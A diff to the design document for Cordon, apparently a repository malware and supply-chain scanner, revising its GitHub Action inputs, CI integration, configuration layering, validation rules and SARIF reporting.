+- Results are immutable: frozen dataclasses, so a caller cannot edit a result and re-serialise it
+  as if a scan produced it.
+- A `Scanner` is reusable: rules are compiled once at construction, not per scan. Two `Scanner`s
+  with different configs can coexist in one process.
+- Output is deterministic: identical inputs give identical findings in a stable order.
+- Bounded memory: `Limits` caps what a scan holds; reaching a limit reports an `OPERATIONAL`
+  finding and marks the result incomplete.
+- No streaming API. Manifest hooks found during the collection pass change how every later
+  finding is scored, so detection cannot begin until that pass completes.
+- Nothing executes code from the target; the network is used only as section 1.2 describes.
 
 ### 2.3 Embedding example
 
@@ -387,194 +370,201 @@ for finding in scanner.scan("/srv/checkout").findings:
 
 ---
 
-## 3. GitHub Action design
+## 3. GitHub Action
 
-### 3.1 Usage
+### 3.1 Flow
+
+```
+  workflow event
+       |
+       v
+  +----------------------+  pull_request_target
+  | action/action.yml    |--------------------->  fail: "will not run under
+  | (composite)          |                        pull_request_target"
+  +----------+-----------+
+             | otherwise
+             v
+  +----------------------+   requirements.txt present        no pin
+  | Install Cordon       |-------------------------+---------------------+
+  | pip --require-hashes |   install, hash-checked |  fail, unless       |
+  +----------+-----------+                         |  allow-unverified-  |
+             |                                     |  install: true      |
+             v                                     +---------------------+
+  verify-install: true --> cordon-scanner verify --online  (fails unless verified)
+             |
+      mode = scan                               mode = decide
+             |                                        |
+             v                                        v
+  cordon-scanner scan --format github      cordon-scanner decide --lock --point ci_gate
+        --format json:cordon-result.json     < decide-question  > cordon-decision.json
+        --format sarif:<sarif-file>           (+ pr-comment when decide-comment: true)
+             |
+             +--> job summary, outputs: findings, complete, sarif-file
+             +--> upload-sarif (category: cordon), even when the gate failed
+             +--> dependency-review: true on a pull request --> cordon-scanner review
+                      --base <PR base sha>; summary, annotations, optional PR comment
+```
+
+### 3.2 Usage
 
 ```yaml
 - uses: Threx-code/cordon/action@<sha>     # pin by commit, not tag
   with:
-    severity: high
-    sarif: true
+    fail-on: high
 ```
 
-That must be the whole minimal case. Everything else has a defensible default.
+### 3.3 Inputs
 
-### 3.2 Full input surface
+Every input reaches the script through the environment, never interpolated into the script text.
 
-```yaml
-- uses: Threx-code/cordon/action@<sha>     # pin by commit, not tag
-  with:
-    target: .                  # path, archive, or purl
-    version: '1.x'             # Cordon version; resolved to an exact pinned digest
-    config: cordon.yaml        # repo config
-    policy: ''                 # org policy path or URL
-    severity: high             # report threshold
-    fail-on: high              # build-failure threshold
-    sarif: true                # produce SARIF
-    sarif-file: cordon.sarif
-    upload-sarif: true         # upload to GitHub Code Scanning
-    comment-pr: true           # comment findings on the PR
-    comment-mode: summary      # summary | inline | both
-    only-changed: false        # on PRs, scan only changed files
-    baseline: ''               # baseline file path
-    fail-on-incomplete: false
-    evidence: masked           # none | masked | hash_only
-    jobs: '0'                  # 0 = auto
-    working-directory: .
-```
+| Input | Default | Meaning |
+|---|---|---|
+| `target` | `.` | Path or archive to scan |
+| `config` | discovered | Repository configuration file |
+| `policy` | none | Organisation policy file (a ceiling) |
+| `severity` | `low` | Report at or above |
+| `fail-on` | `high` | Fail the job at or above |
+| `fail-on-incomplete` | `true` | A degraded scan fails the job |
+| `sarif` / `sarif-file` | `true` / `cordon.sarif` | Produce and name the SARIF file |
+| `evidence` | `masked` | `none`, `masked` or `hash_only` |
+| `working-directory` | `.` | Directory to run in |
+| `verify-install` | `false` | Run `cordon-scanner verify --online` after installing |
+| `allow-unverified-install` | `false` | Install a ref that carries no hash pin |
+| `upload` | `false` | Upload results to Cordon Cloud with the job's OIDC identity |
+| `cloud-url` | Cordon Cloud | Set a fixed value, never from `github.event.*` |
+| `dependency-review` | `false` | On a pull request, run `cordon-scanner review` against the base |
+| `dependency-review-online` | `false` | Also fetch and compare each changed package's releases |
+| `dependency-review-comment` | `false` | Post the review as a pull request comment, updated in place |
+| `mode` | `scan` | `scan` or `decide` |
+| `decide-question`, `decide-comment`, `decide-platform-url`, `decide-owner` | none / `false` | Decide mode: the question file and the pull request comment |
 
-### 3.3 Permissions
+Outputs: `findings` (findings that met the failure policy, excluding suppressed and operational
+ones), `sarif-file`, `complete`.
 
-Documented as the first thing in the README, because getting this wrong is the
-most common failure:
+### 3.4 Permissions
 
 ```yaml
 permissions:
   contents: read           # checkout
   security-events: write   # upload SARIF
-  pull-requests: write     # only if comment-pr: true
+  pull-requests: write     # dependency-review-comment or decide-comment
+  id-token: write          # upload: true (OIDC)
 ```
 
-### 3.4 Behaviour by trigger
+### 3.5 Properties of the action itself
 
-| Trigger | Behaviour |
-|---|---|
-| `pull_request` | Scan the merge result. `only-changed: true` narrows to the diff, but **dependency and manifest analysis always runs on the full tree** — a malicious transitive dependency does not appear in the diff. |
-| `push` | Full scan. SARIF uploaded with the branch ref so Code Scanning tracks it. |
-| `schedule` | Full scan. The right place for network access if a feed is ever added: no PR is blocked on it. |
-| `workflow_dispatch` | Full scan, all inputs overridable. |
-| `merge_group` | Same as `pull_request`. |
-
-**`pull_request_target` is refused.** If the action detects that event it fails
-with an explanatory error, because that trigger runs with a writable token in the
-context of the base repository while checking out untrusted head code — the exact
-shape the tool exists to warn about. The action will not participate in it.
-
-### 3.5 Security properties of the action itself
-
-- **Never echoes findings' raw evidence into logs.** `evidence: masked` is the
-  default, and the action sets `::add-mask::` for any value it must pass between
-  steps.
-- **Pins Cordon by digest.** The `version` input resolves to a container digest or
-  a wheel hash recorded in the action, so a compromised tag cannot change what runs.
-- **Composite action, not a JavaScript action**, so there is no `node_modules` in
-  the action's own supply chain. The action is a Dockerfile reference to a signed
-  distroless image plus a small shell entrypoint containing no detection logic (C6).
-- **Verifies its own signature** with cosign before running, when a key is present.
-- **Fails closed.** If Cordon cannot run, the step fails; it never passes with a
-  warning. The existing `pre-commit` hook already encodes this reasoning and it was
-  the right call: *"a missing, unreadable or non-executable scanner is treated as a
-  FAILED scan, not as 'no scan configured'."*
-
-### 3.6 PR comments
-
-One comment, updated in place (never a new comment per push), keyed by a hidden
-marker. Contains: a severity summary table, the top N findings with file/line
-links, what changed since the last commit, and a link to the full SARIF in Code
-Scanning. `comment-mode: inline` additionally posts review comments on the exact
-diff lines, but only for findings inside the diff — commenting on unchanged lines
-is how these bots get muted.
-
-Evidence in comments is always masked regardless of `evidence:`, because a PR
-comment is more public than a CI log.
+- **Refuses `pull_request_target`.** That trigger gives a job a writable token and the base
+  repository's secrets while it may check out untrusted code.
+- **Composite action**, so there is no `node_modules` in its own supply chain.
+- **Installs with `--require-hashes`.** `action/requirements.txt` carries the digests of the
+  published artefacts and is committed on the commit the release tag points at, so pinning the
+  action by SHA also pins what pip downloads. A ref with no pin refuses to install.
+- **Fails closed.** If Cordon cannot run, the step fails.
+- Third-party actions it calls are pinned to commit SHAs.
 
 ---
 
-## 4. CI/CD integration strategy
+## 4. CI/CD integration
 
-The strategy is one binary and one contract — exit codes plus a file — so no CI
-system needs bespoke support in the engine.
+The contract is one binary: exit codes plus files. No CI system needs bespoke support in the engine.
+
+```
+  CI system ----- runs ----->  cordon-scanner scan  ----- writes ----->  SARIF / JSON / JUnit
+     ^                              |                                         |
+     |                              | exit 0|1|2|3|4                          v
+     +---- gate on exit code -------+                                 platform's report UI
+```
 
 | System | Integration | Ships as |
 |---|---|---|
-| **GitHub Actions** | Composite action + SARIF upload + PR comments | `action/` |
-| **GitLab CI** | Job template emitting GitLab's Dependency/SAST report JSON, plus SARIF | `ci/gitlab/cordon.gitlab-ci.yml` |
-| **Jenkins** | Declarative pipeline snippet; JUnit XML for the test-report UI; `warnings-ng` consumes SARIF | `ci/jenkins/Jenkinsfile.snippet` |
-| **Azure DevOps** | Pipeline task YAML; JUnit for the tests tab; SARIF for Advanced Security | `ci/azure/cordon-task.yml` |
-| **CircleCI / Buildkite / Drone / Woodpecker** | Generic container step | `ci/generic/` |
-| **Pre-commit** | `.pre-commit-hooks.yaml` at the repo root, `--staged` mode | root |
-| **Git hooks** | `cordon-scanner guard install`, fail-closed shims in `.git/hooks` | built in |
+| GitHub Actions | Composite action, SARIF upload, dependency review | `action/` |
+| GitLab CI | Job template | `ci/gitlab/cordon.gitlab-ci.yml` |
+| Jenkins | Pipeline snippet and shared-library step | `ci/jenkins/Jenkinsfile.snippet`, `ci/jenkins/vars/cordonScan.groovy` |
+| Azure DevOps | Pipeline task | `ci/azure/cordon-task.yml` |
+| Bitbucket | Pipe and Code Insights report | `ci/bitbucket/` |
+| CircleCI | Orb | `ci/circleci/orb.yml` |
+| Buildkite | Pipeline | `ci/buildkite/pipeline.yml` |
+| Any other | Container step | `ci/generic/scan.sh` |
+| pre-commit | `.pre-commit-hooks.yaml`: `cordon-scanner` (`scan --staged --fail-on critical --quiet`, pre-commit) and `cordon-scanner-full` (`scan --fail-on high --quiet`, pre-push) | repository root |
+| Git hooks | `cordon-scanner guard install` | built in |
 
-**Generic contract**, which is all a new system needs:
+Generic contract, as `ci/generic/scan.sh` runs it (read-only source, no network, one writable
+output directory):
 
 ```bash
-docker run --rm -v "$PWD:/scan:ro" \
-  ghcr.io/threx-code/cordon:<version>@sha256:… \
-  scan /scan --format sarif:/scan/cordon.sarif --fail-on high
-# 0 clean · 1 findings · 2 error · 3 config · 4 incomplete
+docker run --rm --network none -e CORDON_OFFLINE=1 --read-only --cap-drop ALL \
+  --security-opt no-new-privileges --user 65534:65534 \
+  -v "$PWD:/scan:ro" -v "$PWD/out:/out" \
+  ghcr.io/threx-code/cordon:<version> \
+  scan /scan --fail-on high --format text --format sarif:/out/cordon.sarif
+# 0 clean, 1 findings, 2 scanner error, 3 config error, 4 incomplete
 ```
-
-Read-only mount, no network, no host home directory — the same isolation posture
-as `sandboxed-install.sh`.
 
 ### 4.1 Recommended gate policy
 
-A gate set to critical-only reliably accumulates a backlog of high-severity
-findings that nobody is required to act on, and a large share of those are
-typically closed by a patch-level version bump. The thresholds below assume the
-gate should be tight where the cost of stopping is low, and advisory where it is
-not:
+```
+  pre-commit      --fail-on critical          fast; never the thing people bypass
+  pull request    --fail-on high              the gate that holds the line
+  push to main    --fail-on high              same
+  nightly         --fail-on medium            non-blocking: makes the backlog visible
+  release         --fail-on medium --fail-on-incomplete     a degraded scan must not pass
+```
 
-| Trigger | `--fail-on` | Rationale |
-|---|---|---|
-| Pre-commit | `critical` + `category:malicious` | Must be fast and must never be the thing people learn to bypass |
-| Pull request | `high` | The gate that actually holds the line |
-| Push to main | `high` | Same |
-| Nightly / scheduled | `medium`, non-blocking | Where the backlog becomes visible without blocking anyone |
-| Release | `medium` + `--fail-on-incomplete` | The one place a degraded scan must not pass |
+`--fail-on` takes one severity. To fail on a category whatever its severity, set
+`policy.fail_on` in the configuration (`- category: malicious`).
 
 ---
 
-## 5. Configuration specification
+## 5. Configuration
+
+The full key reference is `docs/10-CONFIGURATION.md`. This section is the shape.
 
 ### 5.1 Layering and precedence
 
 ```
-CLI flags                       (highest)
-  ↓
-Organisation policy             --policy PATH or URL#sha256=…, else CORDON_POLICY
-  ↓  ← acts as a CEILING on everything below (C3, T6)
-Repository config               --config PATH, else the first of cordon.yaml, cordon.yml,
-                                .cordon.yaml, .cordon.yml at the root (YAML only)
-  ↓
-Built-in defaults               (lowest)
+  +------------------------------------------------------------------+
+  | CLI flags                                          (highest)     |
+  +------------------------------+-----------------------------------+
+                                 v
+  +------------------------------------------------------------------+
+  | Organisation policy   --policy PATH or URL#sha256=..., else      |
+  |                       CORDON_POLICY          acts as a CEILING   |
+  +------------------------------+-----------------------------------+
+                                 v     (a repo config that breaks the ceiling: exit 3)
+  +------------------------------------------------------------------+
+  | Repository config     --config PATH, else the first of           |
+  |                       cordon.yaml, cordon.yml, .cordon.yaml,     |
+  |                       .cordon.yml at the root (YAML only)        |
+  +------------------------------+-----------------------------------+
+                                 v
+  +------------------------------------------------------------------+
+  | Built-in defaults                                  (lowest)      |
+  +------------------------------------------------------------------+
 ```
+
+A configuration file discovered inside the scan target is part of the untrusted input: raising
+limits and adding rule packs from it are withheld, and an exclusion it adds is recorded and
+reported. `--config` names a file the operator chose.
 
 ### 5.2 Repository config
 
 ```yaml
-# cordon.yaml — validated strictly; unknown keys are an error, not a warning.
+# cordon.yaml - validated strictly; unknown keys are an error, not a warning.
 version: 1
 
 scan:
   severity_threshold: medium      # report at or above
   confidence_threshold: medium
-
-  detectors:
-    capability:   true
-    obfuscation:  true
-    secrets:      true
-    manifest:     true
-    lockfile:     true
-    dependency:   true
+  detectors:                      # id: true|false; ids as in `scan --detector ID`
+    manifest: true
+    secrets: true
+    dependency: true
     advisory: true
-    ci:           true
-    container:    true
-    iac:          true
-    repository:   true
-    script:       true
-
   exclude:
     - node_modules/
-    - vendor/
     - "**/*.generated.go"
-
-  # Paths that are scanned but exempt from length-based heuristics only.
-  minified:
+  minified:                       # scanned, but exempt from length-based heuristics only
     - "**/*.min.js"
-    - "**/*.map"
-
   limits:
     max_file_bytes: 10485760
     max_total_bytes: 5368709120
@@ -584,27 +574,18 @@ scan:
     max_archive_ratio: 200
     max_archive_depth: 8
     max_archive_entries: 50000
+  max_intel_age: 604800           # seconds; older intel makes the scan incomplete
 
 policy:
   fail_on:
     - critical
     - high
-    - category: malicious        # any severity
+    - category: malicious         # any severity
   fail_on_incomplete: false
-  # Ecosystems no advisory source covers whose gap the project accepts: still reported as
-  # unchecked (OPERATIONAL.ADVISORY.NO_FEED.001), no longer an incomplete scan. Unset accepts
-  # none; an organisation policy that sets it keeps only what both accept.
-  accept_no_feed: [homebrew]
-  # Reported in full, and not a reason to stop a release: these describe how a
-  # project configured its own infrastructure and pipelines. `[]` fails on
-  # everything, which is the pre-0.3 behaviour. A `malicious` finding in one of
-  # these domains still fails -- the category is the stronger claim.
-  advisory_domains:
-    - infrastructure
-    - container
-    - cicd
+  accept_no_feed: [homebrew]      # ecosystems no advisory source covers: reported as unchecked
+  advisory_domains: [infrastructure, container, cicd]   # reported, not a reason to stop a release
 
-evidence: masked                 # none | masked | hash_only
+evidence: masked                  # none | masked | hash_only
 
 suppressions:
   - rule: SUSPECT.REGISTRY.SELF_PUBLISH.001
@@ -617,15 +598,20 @@ suppressions:
     expires: 2027-01-01
 
 rules:
-  packs:
-    - cordon-builtin
-  extra:
-    - .cordon/rules/org.yaml
+  packs: [cordon-builtin]
+  extra: [.cordon/rules/org.yaml]
+  disabled: []
 ```
+
+Top-level keys: `version`, `scan`, `policy`, `evidence`, `suppressions`, `rules`, `notify`.
+Further `scan` keys: `include`, `offline`, `reachability`, `expand_archives`, `intel_feed`,
+`allow_plugins`, `profile`, `internal_namespaces`, `allowed_action_owners`. Further `policy`
+keys: `min_confidence_to_fail`, `hardening`, `max_major_drift`, `packages`, `licenses`,
+`accepted_gaps`.
 
 ### 5.3 Organisation policy
 
-Everything in the repo config, plus the constraints that make it a ceiling:
+The repository keys above, plus the constraints that make it a ceiling:
 
 ```yaml
 version: 1
@@ -636,10 +622,12 @@ issuer: security@acme.example
 enforce:
   detectors_required: [capability, manifest, lockfile, dependency, advisory]
   min_severity_threshold: medium       # a repo may not set this higher
+  min_confidence_threshold: medium
   max_total_timeout: 1800
   allow_network: false
   allow_plugins: false
   allow_extra_rule_packs: false
+  allow_limit_increase: false
 
 suppressions:
   max_duration_days: 90
@@ -648,115 +636,113 @@ suppressions:
   forbid_categories: [malicious]       # never suppressible at repo level
   forbid_path_only: true               # every suppression names a rule AND a path
 
-scoring:
-  weights:                             # versioned, diffable, never silent
-    install_time: 15
-    credential_access: 12
-    network_egress: 10
-    obfuscated: 10
-    dev_only: -8
-
 fail_on:
   - critical
   - high
   - category: malicious
 ```
 
+An organisation policy may also be fetched once with `config fetch-policy URL#sha256=<hex>` and
+read offline afterwards. A policy URL must carry a digest, because this document is the ceiling.
+
 ### 5.4 Validation rules
 
-Strict by construction, because a permissive config parser is a scanner-blinding
-primitive (T6):
+- Unknown keys are errors (exit 3). A typo'd `sevrity_threshold` must not silently mean "default".
+- Every suppression needs `rule`, `path`, `justification` (at least 40 characters) and `expires`.
+- `expires` must be in the future and within the organisation maximum. An expired suppression
+  stops suppressing and is reported.
+- A repository config that violates the ceiling is exit 3 with the conflict named, never silently
+  clamped.
+- `policy.fail_on: []` is refused: "fail on nothing" would leave a verdict that looks real.
+- Config is data: no expressions, no includes, no environment interpolation.
 
-- **Unknown keys are errors** (exit 3), never warnings. A typo'd
-  `sevrity_threshold` must not silently mean "default".
-- **Every suppression requires `rule`, `path`, `justification` (≥40 chars) and
-  `expires`.** There is no path-only or rule-only form.
-- **`expires` must be in the future and within the org maximum.** An expired
-  suppression stops suppressing *and* emits a `POLICY` finding.
-- **A repo config that violates the org ceiling is exit 3 with the specific
-  conflict named**, never silently clamped. Clamping quietly leaves the
-  repository owner believing a setting is in force when it is not, and a control
-  that reads as protective while doing nothing also stops anybody from looking
-  for the real gap.
-- **Config is data.** No expressions, no includes from URLs, no environment
-  interpolation in a repo config (org policy may use env for secrets only).
+`cordon-scanner config validate` exits 0 or 3 and is a one-line CI step. `config explain`
+prints the effective value of every setting with the layer it came from.
 
-`cordon-scanner config validate` exits 0/3 and is a one-line CI step. `cordon-scanner config
-explain` prints the effective value of every setting with its originating layer.
+### 5.5 Environment variables
+
+| Variable | Effect |
+|---|---|
+| `CORDON_OFFLINE=1` | No network at all (as `--offline`) |
+| `CORDON_NO_ADVISORY_REFRESH=1` | Skip the OSV refresh only |
+| `CORDON_POLICY` | Organisation policy path or URL |
+| `CORDON_CACHE_DIR` | Where cache entries live (else `$XDG_CACHE_HOME/cordon`, else `~/.cache/cordon`); the cache's authentication key is not movable by it |
+| `CORDON_REGISTRY_TOKENS`, `CORDON_KEYRINGS`, `CORDON_RULE_FILE`, `CORDON_CLAMAV`, `CORDON_JUDGE` | Operator-only counterparts of the flags of the same name |
+| `CORDON_NOTIFY_WEBHOOK`, `CORDON_NOTIFY_SLACK`, `CORDON_NOTIFY_TEAMS`, `CORDON_NOTIFY_WEBHOOK_SECRET` | Notification channel URLs and signing secret |
+| `CORDON_GITHUB_TOKEN` | Raises GitHub API limits for `--online`; sent to `api.github.com` only |
+| `CORDON_MODEL_TOKEN`, `CORDON_CLOUD_URL`, `CORDON_CONFIG_DIR` | Model server token, Cloud API base, sign-in state folder |
 
 ---
 
-## 6. Reporting and SARIF architecture
+## 6. Reporting
 
 ### 6.1 Separation
 
-The reporting layer never sees the engine and the engine never imports a reporter:
-
-```python
-class Reporter(Protocol):
-    id: str
-    media_type: str
-    def render(self, result: ScanResult, opts: ReportOptions) -> Iterator[bytes]: ...
+```
+                      ScanResult
+                          |
+        +-----------------+------------------+
+        v                 v                  v
+   json (canonical)   text, markdown,     sarif, junit, codeclimate,
+        |             github              vex, facts, statement
+        |
+        +--> cordon-scanner report convert PATH -f FMT   (any format, no re-scan)
 ```
 
-`render` is a generator so large results stream to disk without materialising.
-Reporters are pure functions of `ScanResult`; two reporters over one result cannot
-disagree, and `cordon-scanner report convert` can re-render a saved JSON result into SARIF
-months later without re-scanning.
+The reporting layer never sees the engine and the engine never imports a reporter. A reporter
+is a pure function of the result, `render(result, options) -> Iterator[bytes]`, so large results
+stream to disk and two reporters over one result cannot disagree. The reporter classes are
+internal, not part of `__all__`.
 
 ### 6.2 Formats
 
 | Format | Consumer | Notes |
 |---|---|---|
-| `text` | Humans | ANSI colour, auto-disabled when not a TTY or when `NO_COLOR` is set |
-| `json` | Automation, the canonical form | Schema-versioned; every other format is derivable from it |
+| `text` | Humans | Colour only on a terminal; `--no-color` or `NO_COLOR` turns it off |
+| `json` | Automation, canonical | Keys: `schema_version`, `engine_version`, `rulepack_version`, `rulepack_hash`, `config_hash`, `complete`, `content_complete`, `advisory_complete`, `findings`, `dependencies`, `stats`, `repository`, `intel`, `verdict` and more; contract in `schemas/cordon-findings-v1.schema.json` |
 | `sarif` | GitHub Code Scanning, Azure DevOps, DefectDojo | SARIF 2.1.0 |
-| `junit` | Jenkins, Azure, CircleCI test tabs | One testcase per rule; failures carry the finding |
-| `markdown` | PR comments, summaries | Also drives `$GITHUB_STEP_SUMMARY` |
-| `github` | Actions annotations | `::error file=…,line=…::` |
-| `cyclonedx` | SBOM consumers | Dependency inventory with `vulnerabilities` |
-| `sbom-spdx` | SBOM consumers | SPDX 2.3 |
+| `junit` | Jenkins, Azure, CircleCI test tabs | One testcase per rule; a finding is a failure, a suppressed one is skipped |
+| `markdown` | PR comments, summaries | |
+| `github` | Actions annotations | |
+| `codeclimate` | GitLab Code Quality | |
+| `vex` | VEX consumers | |
+| `facts`, `statement` | Cordon Cloud | Facts export; in-toto statement |
 
-**JSON is canonical.** SARIF, JUnit and Markdown are transformations of it. This
-is what makes `report convert` possible and what guarantees the formats cannot
-drift apart.
+Bills of materials are separate from scan output: `sbom generate --format cyclonedx|spdx`,
+`--ai` for the AI bill of materials, `--vulnerabilities` to embed advisory matches.
 
 ### 6.3 SARIF mapping
 
-The mapping is where most tools produce technically-valid but practically-useless
-SARIF. Decisions:
-
 | SARIF field | Cordon source | Note |
 |---|---|---|
-| `tool.driver.name` | `"Cordon"` | |
-| `tool.driver.version` | engine version | |
-| `tool.driver.rules[]` | every rule that *could* fire, not only those that did | Code Scanning needs the full catalogue to render rule pages |
-| `rules[].id` | `Finding.rule_id` | `MALWARE.EXFIL.001` |
-| `rules[].defaultConfiguration.level` | severity → `error`/`warning`/`note` | critical+high → `error`; medium → `warning`; low+info → `note` |
-| `rules[].properties.security-severity` | risk score as a string `"9.2"` | **This is what GitHub actually sorts and filters on.** Score/10, one decimal. |
-| `rules[].properties.tags` | `["security", category, ecosystem, …]` | `security` tag is required for Code Scanning to treat it as a security alert |
-| `rules[].help.markdown` | message + remediation + explanation | The rule page a developer lands on |
-| `results[].ruleId` | `Finding.rule_id` | |
-| `results[].level` | may differ from default when confidence lowers it | |
-| `results[].message.text` | `Finding.message` | Never contains evidence |
-| `results[].locations[]` | `Location` → `physicalLocation` with `region` | Byte offsets included alongside line/col |
-| `results[].partialFingerprints.cordonFingerprint/v1` | `Finding.fingerprint` | **Load-bearing:** this is how Code Scanning tracks an alert across commits without re-alerting on a reformat |
-| `results[].suppressions[]` | suppression with justification | Suppressed findings are emitted, not dropped |
-| `results[].properties.risk` | full factor breakdown | Preserves explainability into the SARIF |
-| `results[].relatedLocations[]` | correlated findings | The chain for a composite finding |
-| `runs[].invocations[0].executionSuccessful` | `result.complete` | A degraded scan says so in the SARIF |
-| `runs[].automationDetails.id` | `cordon/<profile>` | Groups runs in Code Scanning |
-| `runs[].versionControlProvenance` | repo URI + revision | |
+| `tool.driver.name`, `version` | `"Cordon"`, engine version | |
+| `tool.driver.rules[]` | each rule that fired, sorted by id | `ruleIndex` on a result points into it |
+| `rules[].defaultConfiguration.level` | severity | critical and high: `error`; medium: `warning`; low and info: `note` |
+| `rules[].properties.security-severity` | risk score / 10, as a string | What GitHub sorts and filters on |
+| `rules[].properties.tags` | `security`, the category, the finding's capabilities | `security` makes it a security alert |
+| `rules[].help.markdown` | summary, message, remediation, escalations, references | The rule page |
+| `results[].level`, `ruleId`, `message.text` | severity, rule id, message | The message holds no evidence |
+| `results[].locations[]` | `Location` as `physicalLocation` with `region` | Line, column, `byteOffset`, `byteLength` |
+| `results[].partialFingerprints.cordonFingerprint/v1` | `Finding.fingerprint` | How Code Scanning tracks an alert across commits |
+| `results[].properties` | `risk`, `confidence`, `category`, `detector`, `riskFactors`, `matchHash` | The score breakdown travels with the result |
+| `results[].suppressions[]` | the suppression's justification, expiry, approver | Suppressed findings are emitted when suppressed output is shown |
+| `invocations[0].executionSuccessful` | `result.complete` | A degraded scan says so |
+| `invocations[0].toolExecutionNotifications` | `OPERATIONAL` findings | |
+| `automationDetails.id` | `cordon/<config_hash>` | |
+| `versionControlProvenance` | repository URI and revision | When known |
+| `properties` (run) | `rulepack`, `rulepackHash`, `configHash`, `complete`, rule gaps | |
 
-Two properties carry disproportionate weight and are worth stating explicitly:
-`security-severity` is what GitHub sorts on (a SARIF without it renders every
-finding as equally important), and `partialFingerprints` is what prevents an
-alert storm every time a file is reformatted.
+`security-severity` is what a platform ranks by (without it every finding looks equally
+important) and `partialFingerprints` prevents an alert storm when a file is reformatted.
 
 ### 6.4 Redaction in reports
 
-`evidence: masked` is applied **at finding construction**, not at render time, so
-no reporter can accidentally emit unredacted content. `full` requires an explicit
-flag and is refused entirely for `secrets`-category findings. Markdown and
-`github` formats force masking regardless of setting, because their output is more
-public than a log file.
+`--evidence masked` (default), `hash_only` and `none` select how much matched text a finding
+carries. The stricter of the flag and each rule's own policy wins, so `none` takes effect only
+for rules that permit it (no shipped rule does). Secret findings are always hash-only. There is
+no mode that prints a secret in full.
+
+`--audit-log PATH` appends one JSON line per scan: `ts`, `event`, `cordon_version`, `rulepack`,
+`rulepack_sha256`, `config_sha256`, `policy`, `target_kind`, `repo` (credentials masked),
+`revision`, `files_scanned`, `findings` (counts), `suppressions_applied`,
+`suppressions_truncated`, `complete`, `duration_ms`, `exit_code`. It never holds file content.
